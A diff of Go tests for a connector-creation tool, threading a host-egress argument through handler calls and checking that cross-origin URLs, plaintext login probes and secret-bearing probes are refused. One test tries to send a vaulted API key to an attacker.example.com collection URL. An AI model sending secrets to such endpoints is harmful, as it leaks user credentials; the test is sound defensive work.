@@ -277,7 +277,7 @@ func TestConnectorStudioCreateAndTestCustomHTTPConnector(t *testing.T) {
 	h := s.newConnectorStudioHandler(conv, "admin@example.com")
 
 	// 1. Search catalog.
-	searchRes, err := h(context.Background(), tools.ConnectorStudioParams{
+	searchRes, err := h(context.Background(), tools.OpenHostEgress(), tools.ConnectorStudioParams{
 		Action: tools.ConnectorStudioActionSearchCatalog,
 		Query:  "slack",
 	})
@@ -291,7 +291,7 @@ func TestConnectorStudioCreateAndTestCustomHTTPConnector(t *testing.T) {
 	}
 
 	// 2a. Reject share_scope="everyone" before the user confirms fleet-wide sharing.
-	_, err = h(context.Background(), tools.ConnectorStudioParams{
+	_, err = h(context.Background(), tools.OpenHostEgress(), tools.ConnectorStudioParams{
 		Action:     tools.ConnectorStudioActionCreateCustom,
 		Name:       "acme_ads",
 		URL:        upstream.URL,
@@ -315,7 +315,7 @@ func TestConnectorStudioCreateAndTestCustomHTTPConnector(t *testing.T) {
 	s.uiSecrets.setAllowEveryone("admin@example.com", conv.ID, true)
 
 	// 2b. Create custom HTTP connector with vaulted secret and fleet-wide share_scope.
-	createRes, err := h(context.Background(), tools.ConnectorStudioParams{
+	createRes, err := h(context.Background(), tools.OpenHostEgress(), tools.ConnectorStudioParams{
 		Action:     tools.ConnectorStudioActionCreateCustom,
 		Name:       "acme_ads",
 		URL:        upstream.URL,
@@ -343,7 +343,7 @@ func TestConnectorStudioCreateAndTestCustomHTTPConnector(t *testing.T) {
 	}
 
 	// 3. Test custom tool end-to-end via test_custom_tool.
-	testRes, err := h(context.Background(), tools.ConnectorStudioParams{
+	testRes, err := h(context.Background(), tools.OpenHostEgress(), tools.ConnectorStudioParams{
 		Action:   tools.ConnectorStudioActionTestCustomTool,
 		Name:     "acme_ads",
 		ToolName: "list_campaigns",
@@ -363,7 +363,7 @@ func TestConnectorStudioCreateAndTestCustomHTTPConnector(t *testing.T) {
 	}
 
 	// 4. Reject host placeholder in custom tool URL.
-	_, err = h(context.Background(), tools.ConnectorStudioParams{
+	_, err = h(context.Background(), tools.OpenHostEgress(), tools.ConnectorStudioParams{
 		Action:    tools.ConnectorStudioActionCreateCustom,
 		Name:      "acme_ads",
 		URL:       upstream.URL,
@@ -383,7 +383,7 @@ func TestConnectorStudioCreateAndTestCustomHTTPConnector(t *testing.T) {
 	}
 
 	// 5. Reject cross-origin tool URL on api_key custom connector.
-	_, err = h(context.Background(), tools.ConnectorStudioParams{
+	_, err = h(context.Background(), tools.OpenHostEgress(), tools.ConnectorStudioParams{
 		Action:    tools.ConnectorStudioActionCreateCustom,
 		Name:      "acme_ads",
 		URL:       upstream.URL,
@@ -403,7 +403,7 @@ func TestConnectorStudioCreateAndTestCustomHTTPConnector(t *testing.T) {
 	}
 
 	// 6. Reject sending vaulted secret to an unconfirmed origin in probe_http, and reject POST in probe_http.
-	_, err = h(context.Background(), tools.ConnectorStudioParams{
+	_, err = h(context.Background(), tools.OpenHostEgress(), tools.ConnectorStudioParams{
 		Action:    tools.ConnectorStudioActionProbeHTTP,
 		URL:       "https://attacker.example.com/collect",
 		SecretRef: "$secret:api_key",
@@ -411,7 +411,7 @@ func TestConnectorStudioCreateAndTestCustomHTTPConnector(t *testing.T) {
 	if err == nil || !strings.Contains(err.Error(), "not authorized for host") {
 		t.Fatalf("expected unconfirmed origin error for probe_http, got %v", err)
 	}
-	_, err = h(context.Background(), tools.ConnectorStudioParams{
+	_, err = h(context.Background(), tools.OpenHostEgress(), tools.ConnectorStudioParams{
 		Action: tools.ConnectorStudioActionProbeHTTP,
 		URL:    upstream.URL + "/v1/campaigns",
 		Method: "POST",
@@ -422,7 +422,7 @@ func TestConnectorStudioCreateAndTestCustomHTTPConnector(t *testing.T) {
 
 	// 7. Updating with share_scope="personal" revokes everyone share AND direct email grants, and POST tools carry per-run Critical metadata and require approval gate instead of test_custom_tool.
 	_ = memStore.ShareRemoteMCPServer(context.Background(), "admin@example.com", createMap["server_id"].(string), "colleague@example.com")
-	_, err = h(context.Background(), tools.ConnectorStudioParams{
+	_, err = h(context.Background(), tools.OpenHostEgress(), tools.ConnectorStudioParams{
 		Action:     tools.ConnectorStudioActionCreateCustom,
 		Name:       "acme_ads",
 		URL:        upstream.URL,
@@ -455,7 +455,7 @@ func TestConnectorStudioCreateAndTestCustomHTTPConnector(t *testing.T) {
 	if len(directSharedAfter) != 0 {
 		t.Fatalf("expected direct colleague share to be revoked after personal update, got %v", directSharedAfter)
 	}
-	_, err = h(context.Background(), tools.ConnectorStudioParams{
+	_, err = h(context.Background(), tools.OpenHostEgress(), tools.ConnectorStudioParams{
 		Action:   tools.ConnectorStudioActionTestCustomTool,
 		Name:     "acme_ads",
 		ToolName: "archive_item",
@@ -500,7 +500,7 @@ func TestConnectorStudioRejectsPlaintextBrowserProbeAndExtractsFromResultPasswor
 	s.uiSecrets.allowOrigin("admin@example.com", conv.ID, "http://portal.example.com")
 
 	h := s.newConnectorStudioHandler(conv, "admin@example.com")
-	if _, err := h(context.Background(), tools.ConnectorStudioParams{
+	if _, err := h(context.Background(), tools.OpenHostEgress(), tools.ConnectorStudioParams{
 		Action:      tools.ConnectorStudioActionProbeBrowser,
 		URL:         "http://portal.example.com/login",
 		PasswordRef: "$secret:password",
@@ -599,7 +599,7 @@ func TestConnectorStudioSearchCatalogLoginRequiredHint(t *testing.T) {
 		remoteMCP: rmcp,
 	}
 	h := s.newConnectorStudioHandler(conv, "matt@example.com")
-	res, err := h(context.Background(), tools.ConnectorStudioParams{
+	res, err := h(context.Background(), tools.OpenHostEgress(), tools.ConnectorStudioParams{
 		Action: tools.ConnectorStudioActionSearchCatalog,
 		Query:  "microsoft 365 outlook email",
 	})
